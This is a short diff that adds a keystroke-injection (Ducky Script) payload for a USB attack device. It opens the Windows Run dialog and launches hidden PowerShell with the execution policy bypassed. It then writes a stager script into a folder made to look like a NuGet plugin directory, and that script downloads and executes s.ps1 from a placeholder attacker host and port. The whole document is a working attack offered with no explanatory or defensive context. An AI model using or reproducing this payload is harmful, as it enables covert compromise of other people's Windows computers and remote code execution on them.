@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$d="$env:APPDATA\NuGet\plugins\netfx";New-Item $d
+STRING  -ItemType Directory -Force|Out-Null;Set-Content ($d+'\x.ps1') 'IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))' -Force"
+ENTER
